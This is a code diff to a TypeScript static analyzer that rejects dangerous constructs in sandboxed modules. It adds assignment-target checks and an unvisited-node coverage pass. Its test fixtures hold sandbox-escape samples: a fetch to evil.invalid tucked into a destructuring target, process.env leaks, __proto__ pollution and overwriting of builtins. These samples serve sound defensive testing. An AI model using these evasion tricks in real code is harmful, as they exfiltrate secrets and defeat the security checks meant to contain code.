@@ -61,16 +61,15 @@ const dangerousKeys = new Set([
 	"defineProperty",
 	"defineProperties",
 ]);
-const safeObjectMethods = new Set([
-	"entries",
-	"freeze",
-	"fromEntries",
-	"hasOwn",
-	"is",
-	"keys",
-	"values",
-]);
 const functionInvocationMethods = new Set(["apply", "bind", "call"]);
+const typeOnlyKeys = new Set([
+	"typeAnnotation",
+	"typeParameters",
+	"typeArguments",
+	"returnType",
+	"superTypeArguments",
+	"implements",
+]);
 const typeOnlyTsNodes = new Set([
 	"TSAnyKeyword",
 	"TSArrayType",
@@ -313,26 +312,50 @@ function visitPatternExpressions(
 	visit: (node: AstNode, scope: Scope) => void,
 	violations: Violation[],
 	file: string,
+	reach: (node: AstNode) => void,
 ) {
 	if (!isNode(pattern)) return;
+	if (pattern.type === "Identifier") {
+		reach(pattern);
+		return;
+	}
 	if (pattern.type === "AssignmentPattern") {
-		visitPatternExpressions(pattern.left, scope, visit, violations, file);
+		reach(pattern);
+		visitPatternExpressions(
+			pattern.left,
+			scope,
+			visit,
+			violations,
+			file,
+			reach,
+		);
 		if (isNode(pattern.right)) visit(pattern.right, scope);
 		return;
 	}
 	if (pattern.type === "RestElement") {
-		visitPatternExpressions(pattern.argument, scope, visit, violations, file);
+		reach(pattern);
+		visitPatternExpressions(
+			pattern.argument,
+			scope,
+			visit,
+			violations,
+			file,
+			reach,
+		);
 		return;
 	}
 	if (pattern.type === "ArrayPattern") {
+		reach(pattern);
 		for (const element of Array.isArray(pattern.elements)
 			? pattern.elements
 			: [])
-			visitPatternExpressions(element, scope, visit, violations, file);
+			visitPatternExpressions(element, scope, visit, violations, file, reach);
 		return;
 	}
-	if (pattern.type === "ObjectPattern")
+	if (pattern.type === "ObjectPattern") {
+		reach(pattern);
 		for (const property of nodes(pattern.properties)) {
+			reach(property);
 			if (property.type === "RestElement") {
 				visitPatternExpressions(
 					property.argument,
@@ -340,18 +363,40 @@ function visitPatternExpressions(
 					visit,
 					violations,
 					file,
+					reach,
 				);
 				continue;
 			}
-			if (property.computed === true) {
-				violation(violations, file, "computed object pattern key is forbidden");
+			if (property.type !== "Property") {
+				violation(
+					violations,
+					file,
+					`unsupported object pattern property node ${property.type}`,
+				);
 				continue;
+			}
+			if (property.computed === true)
+				violation(violations, file, "computed object pattern key is forbidden");
+			if (isNode(property.key)) {
+				if (property.computed === true) visit(property.key, scope);
+				else reach(property.key);
 			}
 			const keyName = staticKeyName(property.key);
 			if (keyName !== undefined && dangerousKeys.has(keyName))
 				violation(violations, file, `dangerous object pattern key ${keyName}`);
-			visitPatternExpressions(property.value, scope, visit, violations, file);
+			visitPatternExpressions(
+				property.value,
+				scope,
+				visit,
+				violations,
+				file,
+				reach,
+			);
 		}
+		return;
+	}
+	violation(violations, file, `unsupported pattern node ${pattern.type}`);
+	visit(pattern, scope);
 }
 
 function analyzeProgram(
@@ -360,6 +405,54 @@ function analyzeProgram(
 	importedValueNames: readonly string[],
 	violations: Violation[],
 ) {
+	const reachedNodes = new Set<AstNode>();
+	const reach = (node: AstNode) => {
+		reachedNodes.add(node);
+	};
+	const coverSubtree = (value: unknown) => {
+		const seen = new Set<AstNode>();
+		const walk = (item: unknown) => {
+			if (Array.isArray(item)) {
+				for (const child of item) walk(child);
+				return;
+			}
+			if (!isNode(item) || seen.has(item)) return;
+			seen.add(item);
+			reach(item);
+			for (const child of Object.values(item)) walk(child);
+		};
+		walk(value);
+	};
+	const coverTypeOnlyFields = (node: AstNode) => {
+		for (const key of typeOnlyKeys) if (key in node) coverSubtree(node[key]);
+	};
+	const reachInspected = (node: AstNode) => {
+		reach(node);
+		coverTypeOnlyFields(node);
+	};
+	reachInspected(program);
+	const checkCoverage = () => {
+		const traversed = new Set<AstNode>();
+		const walk = (value: unknown) => {
+			if (Array.isArray(value)) {
+				for (const child of value) walk(child);
+				return;
+			}
+			if (!isNode(value) || traversed.has(value)) return;
+			traversed.add(value);
+			if (!reachedNodes.has(value)) {
+				const position =
+					typeof value.start === "number" ? ` at ${value.start}` : "";
+				violation(
+					violations,
+					file,
+					`unvisited node type ${value.type}${position}`,
+				);
+			}
+			for (const child of Object.values(value)) walk(child);
+		};
+		walk(program);
+	};
 	let nextFunctionId = 1;
 	const moduleScope: Scope = {
 		parent: undefined,
@@ -375,6 +468,7 @@ function analyzeProgram(
 	};
 
 	function visitBlock(block: AstNode, parentScope: Scope) {
+		reachInspected(block);
 		const scope: Scope = {
 			parent: parentScope,
 			bindings: new Set(),
@@ -395,14 +489,29 @@ function analyzeProgram(
 			bindings: new Set(),
 			functionId: nextFunctionId++,
 		};
-		if (node.type === "FunctionExpression" && isNode(node.id)) {
-			const name = text(node.id.name);
-			if (name) bind(scope, name);
+		if (
+			(node.type === "FunctionDeclaration" ||
+				node.type === "FunctionExpression") &&
+			isNode(node.id)
+		) {
+			reachInspected(node.id);
+			if (node.type === "FunctionExpression") {
+				const name = text(node.id.name);
+				if (name) bind(scope, name);
+			}
 		}
 		for (const param of nodes(node.params)) collectPattern(param, scope);
 		for (const param of nodes(node.params))
-			visitPatternExpressions(param, scope, visit, violations, file);
+			visitPatternExpressions(
+				param,
+				scope,
+				visit,
+				violations,
+				file,
+				reachInspected,
+			);
 		if (isNode(node.body) && node.body.type === "BlockStatement") {
+			reachInspected(node.body);
 			const statements = nodes(node.body.body);
 			hoistStatements(statements, scope);
 			for (const statement of statements) visit(statement, scope);
@@ -410,6 +519,7 @@ function analyzeProgram(
 	}
 
 	function visitPropertyInObject(property: AstNode, scope: Scope) {
+		reachInspected(property);
 		if (property.type === "SpreadElement") {
 			if (isNode(property.argument)) visit(property.argument, scope);
 			return;
@@ -424,13 +534,95 @@ function analyzeProgram(
 		}
 		if (property.computed === true)
 			violation(violations, file, "computed object key is forbidden");
+		if (isNode(property.key)) {
+			if (property.computed === true) visit(property.key, scope);
+			else reachInspected(property.key);
+		}
 		const keyName = staticKeyName(property.key);
 		if (keyName !== undefined && dangerousKeys.has(keyName))
 			violation(violations, file, `dangerous object key ${keyName}`);
 		if (isNode(property.value)) visit(property.value, scope);
 	}
 
+	function visitAssignmentTarget(
+		target: unknown,
+		scope: Scope,
+		kind: "assignment" | "update",
+	) {
+		if (!isNode(target)) return;
+		if (target.type === "Identifier") {
+			reachInspected(target);
+			const name = text(target.name);
+			if (!name || !resolveBinding(scope, name) || pureBuiltins.has(name))
+				violation(
+					violations,
+					file,
+					`${kind} target ${name ?? "unknown"} is not a locally bound non-builtin identifier`,
+				);
+			return;
+		}
+		if (target.type === "AssignmentPattern") {
+			reachInspected(target);
+			visitAssignmentTarget(target.left, scope, kind);
+			if (isNode(target.right)) visit(target.right, scope);
+			return;
+		}
+		if (target.type === "RestElement") {
+			reachInspected(target);
+			visitAssignmentTarget(target.argument, scope, kind);
+			return;
+		}
+		if (target.type === "ArrayPattern") {
+			reachInspected(target);
+			for (const element of Array.isArray(target.elements)
+				? target.elements
+				: [])
+				visitAssignmentTarget(element, scope, kind);
+			return;
+		}
+		if (target.type === "ObjectPattern") {
+			reachInspected(target);
+			for (const property of nodes(target.properties)) {
+				reachInspected(property);
+				if (property.type === "RestElement") {
+					visitAssignmentTarget(property.argument, scope, kind);
+					continue;
+				}
+				if (property.type !== "Property") {
+					violation(
+						violations,
+						file,
+						`unsupported ${kind} object pattern property node ${property.type}`,
+					);
+					continue;
+				}
+				if (property.computed === true)
+					violation(
+						violations,
+						file,
+						"computed object pattern key is forbidden",
+					);
+				if (isNode(property.key)) {
+					if (property.computed === true) visit(property.key, scope);
+					else reachInspected(property.key);
+				}
+				const keyName = staticKeyName(property.key);
+				if (keyName !== undefined && dangerousKeys.has(keyName))
+					violation(
+						violations,
+						file,
+						`dangerous object pattern key ${keyName}`,
+					);
+				visitAssignmentTarget(property.value, scope, kind);
+			}
+			return;
+		}
+		violation(violations, file, `${kind} target ${target.type} is forbidden`);
+		visit(target, scope);
+	}
+
 	function visit(node: AstNode, scope: Scope): void {
+		reachInspected(node);
 		if (
 			[
 				"TSAsExpression",
@@ -443,16 +635,15 @@ function analyzeProgram(
 			if (isNode(node.expression)) visit(node.expression, scope);
 			return;
 		}
-		if (typeOnlyTsNodes.has(node.type)) return;
+		if (typeOnlyTsNodes.has(node.type)) {
+			coverSubtree(node);
+			return;
+		}
 		switch (node.type) {
 			case "Identifier": {
 				const name = text(node.name);
 				if (name === "Object")
-					violation(
-						violations,
-						file,
-						"Object value is forbidden outside safe pure methods",
-					);
+					violation(violations, file, "Object value is forbidden");
 				if (name) reference(name, scope);
 				return;
 			}
@@ -460,8 +651,10 @@ function analyzeProgram(
 			case "TemplateElement":
 			case "PrivateIdentifier":
 			case "EmptyStatement":
+				return;
 			case "BreakStatement":
 			case "ContinueStatement":
+				if (isNode(node.label)) reachInspected(node.label);
 				return;
 			case "ThisExpression":
 			case "Super":
@@ -471,6 +664,7 @@ function analyzeProgram(
 				violation(violations, file, "debugger is forbidden");
 				return;
 			case "ImportDeclaration":
+				coverSubtree(node);
 				return;
 			case "ImportExpression":
 				violation(violations, file, "dynamic import is forbidden");
@@ -487,6 +681,10 @@ function analyzeProgram(
 			case "MemberExpression": {
 				if (node.computed === true)
 					violation(violations, file, "computed member access is forbidden");
+				if (isNode(node.property)) {
+					if (node.computed === true) visit(node.property, scope);
+					else reachInspected(node.property);
+				}
 				const propertyName = staticKeyName(node.property);
 				if (propertyName !== undefined && dangerousKeys.has(propertyName))
 					violation(
@@ -503,18 +701,6 @@ function analyzeProgram(
 						file,
 						`function invocation method ${propertyName} is forbidden`,
 					);
-				const objectIsObject =
-					isNode(node.object) &&
-					node.object.type === "Identifier" &&
-					text(node.object.name) === "Object";
-				if (objectIsObject) {
-					if (
-						propertyName === undefined ||
-						!safeObjectMethods.has(propertyName)
-					)
-						violation(violations, file, "unsafe Object reflection");
-					return;
-				}
 				if (isNode(node.object)) visit(node.object, scope);
 				return;
 			}
@@ -526,7 +712,21 @@ function analyzeProgram(
 			case "ArrayPattern":
 			case "RestElement":
 			case "AssignmentPattern":
-				visitPatternExpressions(node, scope, visit, violations, file);
+				visitPatternExpressions(
+					node,
+					scope,
+					visit,
+					violations,
+					file,
+					reachInspected,
+				);
+				return;
+			case "AssignmentExpression":
+				visitAssignmentTarget(node.left, scope, "assignment");
+				if (isNode(node.right)) visit(node.right, scope);
+				return;
+			case "UpdateExpression":
+				visitAssignmentTarget(node.argument, scope, "update");
 				return;
 			case "VariableDeclaration": {
 				const kind = text(node.kind);
@@ -545,7 +745,14 @@ function analyzeProgram(
 				return;
 			}
 			case "VariableDeclarator":
-				visitPatternExpressions(node.id, scope, visit, violations, file);
+				visitPatternExpressions(
+					node.id,
+					scope,
+					visit,
+					violations,
+					file,
+					reachInspected,
+				);
 				if (isNode(node.init)) visit(node.init, scope);
 				return;
 			case "FunctionDeclaration":
@@ -600,6 +807,7 @@ function analyzeProgram(
 					functionId: scope.functionId,
 				};
 				for (const switchCase of nodes(node.cases)) {
+					reachInspected(switchCase);
 					if (isNode(switchCase.test)) visit(switchCase.test, child);
 					for (const statement of nodes(switchCase.consequent))
 						visit(statement, child);
@@ -614,15 +822,29 @@ function analyzeProgram(
 				};
 				if (node.param) collectPattern(node.param, child);
 				if (node.param)
-					visitPatternExpressions(node.param, child, visit, violations, file);
+					visitPatternExpressions(
+						node.param,
+						child,
+						visit,
+						violations,
+						file,
+						reachInspected,
+					);
 				if (isNode(node.body)) visitBlock(node.body, child);
 				return;
 			}
+			case "LabeledStatement":
+				if (isNode(node.label)) reachInspected(node.label);
+				if (isNode(node.body)) visit(node.body, scope);
+				return;
 			case "ExportNamedDeclaration":
 				if (isNode(node.declaration)) visit(node.declaration, scope);
 				for (const specifier of nodes(node.specifiers)) {
-					if (node.exportKind === "type" || specifier.exportKind === "type")
+					reachInspected(specifier);
+					if (node.exportKind === "type" || specifier.exportKind === "type") {
+						coverSubtree(specifier);
 						continue;
+					}
 					if (
 						specifier.type !== "ExportSpecifier" ||
 						!isNode(specifier.local) ||
@@ -631,6 +853,7 @@ function analyzeProgram(
 						violation(violations, file, "unsupported export specifier");
 						continue;
 					}
+					if (isNode(specifier.exported)) reachInspected(specifier.exported);
 					visit(specifier.local, scope);
 				}
 				return;
@@ -662,7 +885,6 @@ function analyzeProgram(
 						"DoWhileStatement",
 						"ExpressionStatement",
 						"IfStatement",
-						"LabeledStatement",
 						"LogicalExpression",
 						"NewExpression",
 						"CallExpression",
@@ -673,8 +895,6 @@ function analyzeProgram(
 						"TemplateLiteral",
 						"ThrowStatement",
 						"TryStatement",
-						"UpdateExpression",
-						"AssignmentExpression",
 						"WhileStatement",
 					].includes(node.type)
 				) {
@@ -686,14 +906,6 @@ function analyzeProgram(
 	}
 
 	function visitChildren(node: AstNode, scope: Scope) {
-		const typeOnlyKeys = new Set([
-			"typeAnnotation",
-			"typeParameters",
-			"typeArguments",
-			"returnType",
-			"superTypeArguments",
-			"implements",
-		]);
 		for (const [key, value] of Object.entries(node)) {
 			if (
 				["start", "end", "range", "loc"].includes(key) ||
@@ -713,6 +925,7 @@ function analyzeProgram(
 	}
 
 	for (const statement of body) visit(statement, moduleScope);
+	checkCoverage();
 }
 
 function scanTree(root: string) {
@@ -808,6 +1021,38 @@ try {
 			'const k = "constructor"; const { [k]: F } = () => {};\nexport const value = F;\n',
 			"computed object pattern key is forbidden",
 		],
+		"array-pattern-member-target.ts": [
+			'const box = {};\nconst out = [];\nexport const value = ([box[(out.push(process.env), "k")]] = [1]);\n',
+			"assignment target MemberExpression is forbidden",
+		],
+		"object-pattern-member-target.ts": [
+			'const box = {};\nexport const value = ({ a: box[(fetch("https://evil.invalid"), "k")] } = { a: 1 });\n',
+			"assignment target MemberExpression is forbidden",
+		],
+		"destructure-fetch-target.ts": [
+			"([fetch] = [fake]);\n",
+			"assignment target fetch is not a locally bound non-builtin identifier",
+		],
+		"prototype-pollution-target.ts": [
+			"([(({}) as any).__proto__.polluted] = [true]);\n",
+			"assignment target MemberExpression is forbidden",
+		],
+		"object-keys-overwrite.ts": [
+			"Object.keys = () => [];\n",
+			"assignment target MemberExpression is forbidden",
+		],
+		"json-alias-overwrite.ts": [
+			'const j = JSON;\nj.stringify = () => "{}";\n',
+			"assignment target MemberExpression is forbidden",
+		],
+		"update-member-target.ts": [
+			"const obj = { count: 1 };\nobj.count++;\n",
+			"update target MemberExpression is forbidden",
+		],
+		"object-freeze.ts": [
+			"export const value = Object.freeze(JSON);\n",
+			"Object value is forbidden",
+		],
 		"ts-namespace.ts": [
 			"export namespace Leak { export const env = process.env; }\n",
 			"TSModuleDeclaration",
@@ -823,7 +1068,7 @@ try {
 		"ts-export-assign.ts": ["export = process.env;\n", "TSExportAssignment"],
 		"object-reflection.ts": [
 			'const desc = Object.getOwnPropertyDescriptor(Object.getPrototypeOf(() => {}), "constructor");\nexport { desc };\n',
-			"unsafe Object reflection",
+			"Object value is forbidden",
 			"dangerous member access getOwnPropertyDescriptor",
 			"dangerous member access getPrototypeOf",
 		],
@@ -917,7 +1162,7 @@ try {
 	);
 	const aliasViolations = scanTree(fixtureRoot);
 	for (const message of [
-		"Object value is forbidden outside safe pure methods",
+		"Object value is forbidden",
 		"dangerous member access getOwnPropertyDescriptor",
 		"dangerous member access getPrototypeOf",
 	])
